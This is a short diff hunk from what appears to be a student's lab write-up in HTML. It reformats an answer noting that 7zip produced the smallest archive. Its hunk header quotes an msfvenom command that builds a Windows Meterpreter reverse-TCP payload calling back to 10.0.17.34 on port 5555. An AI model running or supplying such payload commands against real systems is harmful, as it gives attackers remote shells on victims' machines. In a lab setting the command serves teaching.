@@ -387,7 +387,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 <h1> Task 3: Questions to Answer </h1>
 
 <h3> Which archive format produced the smallest file? </h3>
-The archive format that produced the smallest file was 7zip, with a length of 11,743 compared to the next smallest produced file, 12,269. This is not surprising to me, as 7Zip is a very commonly used compression format for its practicality and effectivness. 
+<p> The archive format that produced the smallest file was 7zip, with a length of 11,743 compared to the next smallest produced file, 12,269. This is not surprising to me, as 7Zip is a very commonly used compression format for its practicality and effectivness. </p>
 
 
 
